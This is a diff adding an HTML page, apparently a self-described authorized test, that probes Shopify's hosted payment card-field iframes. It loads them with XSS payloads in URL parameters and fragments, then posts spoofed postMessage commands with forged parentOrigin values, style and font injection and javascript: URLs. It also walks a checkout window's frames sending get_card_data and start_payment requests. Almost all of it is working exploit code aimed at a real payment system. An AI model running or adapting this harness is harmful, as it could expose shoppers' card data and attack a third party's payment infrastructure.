@@ -1,0 +1,27 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>Card field message test</title>
+<p>Authorized security test on our own store. Sends markup to hosted field pages and checks that nothing runs. Type no card data here.</p>
+<button id=co>Open own checkout</button> <button id=send>Message the checkout frames</button>
+<div id=f></div><pre id=o></pre>
+<script>
+const H='https://checkout.pci.shopifyinc.com',M='<img src=x onerror=alert(document.domain)>"\'><svg onload=alert(document.domain)>';
+const B={legacy:'/number',b5ae:'/build/5ae8bbe/number-ltr.html',b75a:'/build/75a428d/number-ltr.html',b04e:'/build/04ed4e1/number-ltr.html',b5cd:'/build/5cdd519/number-ltr.html',b27b:'/build/27bcf73/number-ltr.html',bf12:'/build/f128f5f/number-ltr.html',b1fb:'/build/1fba854/number-ltr.html',scan:'/build/1fba854/scanner-ltr.html'};
+window.log=[];
+addEventListener('message',e=>{let n=Object.keys(fr).find(k=>fr[k].contentWindow===e.source)||'other';log.push([n,e.origin,String(e.data).slice(0,220)]);o.textContent=log.map(x=>x.join(' | ')).join('\n').slice(0,6000)});
+const fr={},q='?identifier='+encodeURIComponent(M)+'&locationURL='+encodeURIComponent('javascript:alert(document.domain)//'+M)+'&fonts[]='+encodeURIComponent(M)+'&localFonts[]='+encodeURIComponent(encodeURIComponent(JSON.stringify({name:M,source:'url(javascript:alert(1))'})));
+for(const k in B){const d=document.createElement('div');d.textContent=k;const i=document.createElement('iframe');i.name='zq-'+k;i.style='width:600px;height:44px;display:block';i.src=H+B[k]+q+(k=='scan'?'':'#'+encodeURIComponent(M));d.append(i);f.append(d);fr[k]=i}
+const helper=document.createElement('iframe');document.body.append(helper);
+const hs=helper.contentDocument.createElement('script');hs.textContent='window.go=(w,m)=>w.postMessage(m,"*")';helper.contentDocument.body.append(hs);
+const msg=x=>'cardfields:'+JSON.stringify(x);
+// 1. init from a window that is not the parent, claiming a made-up parentOrigin; 2. real init; 3. all text fields
+window.initNotParent=()=>{for(const k in fr)helper.contentWindow.go(fr[k].contentWindow,msg({action:'init',fields:{number:'zq-'+k},parentOrigin:location.origin,locale:'en',translation:'NOTPARENT '+k}))};
+window.initParent=()=>{for(const k in fr)fr[k].contentWindow.postMessage(msg({action:k=='scan'?'scanner_init':'init',nonce:'zqnonce',fields:{number:'zq-'+k},parentOrigin:location.origin,locale:M,translation:'PARENT '+k,styles:{color:'red'},text:{title:M}}),'*')};
+window.payload=()=>{for(const k in fr){const w=fr[k].contentWindow,s=x=>w.postMessage(msg(x),'*');
+s({action:'translation',translation:M});s({action:'tooltip',tooltip:M});s({action:'error',error:M});s({action:'placeholder_content',content:'PH '+M});
+s({action:'style',styles:{color:'green','font-family':M,width:'url(javascript:alert(1))','background-color':'yellow'}});
+s({action:'load_fonts',fonts:{google:[M,'//x'],local:[{name:M,source:'url(javascript:alert(1))'}]}});
+s({action:'card_field_configuration',fieldConfiguration:{required:true,name:M}})}};
+const A=['number','expiry'];let w;
+co.onclick=()=>{w=window.open('https://xenoids-sh4-b.myshopify.com/cart/69117768958031:1')};
+send.onclick=()=>{let n=0;const walk=x=>{for(let i=0;i<x.length;i++){x[i].postMessage(msg({action:'placeholder_content',content:'FOREIGN <b>'+(n++)}),'*');x[i].postMessage(msg({action:'get_card_data',requestId:'zq',parentOrigin:'https://xenoids-sh4-b.myshopify.com'}),'*');x[i].postMessage(msg({action:'start_payment',requestId:'zq',fields:['x']}),'*');walk(x[i])}};walk(w);log.push(['sent',n])};
+</script>
